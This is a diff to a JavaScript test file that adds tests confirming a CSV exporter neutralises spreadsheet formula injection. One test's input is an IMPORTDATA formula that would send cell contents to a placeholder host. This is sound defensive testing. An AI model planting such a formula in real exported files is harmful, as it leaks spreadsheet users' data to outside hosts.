@@ -6,6 +6,16 @@ describe('toCsv', () => {
   it('quotes every field and doubles the quotes inside one', () => {
     expect(toCsv([['0104001', 'Pérez, "Juan"']])).toBe('"0104001","Pérez, ""Juan"""\n')
   })
+
+  it('defuses a field a spreadsheet would run as a formula', () => {
+    expect(toCsv([['=IMPORTDATA("https://x/?"&A2)', '+1', '-1', '@SUM(A1)', '\t=1']])).toBe(
+      `"'=IMPORTDATA(""https://x/?""&A2)","'+1","'-1","'@SUM(A1)","'\t=1"\n`,
+    )
+  })
+
+  it('leaves a formula character alone when it is not the first one', () => {
+    expect(toCsv([['Equipo =1', 'a-b', '0.5']])).toBe('"Equipo =1","a-b","0.5"\n')
+  })
 })
 
 describe('teamsCsv', () => {
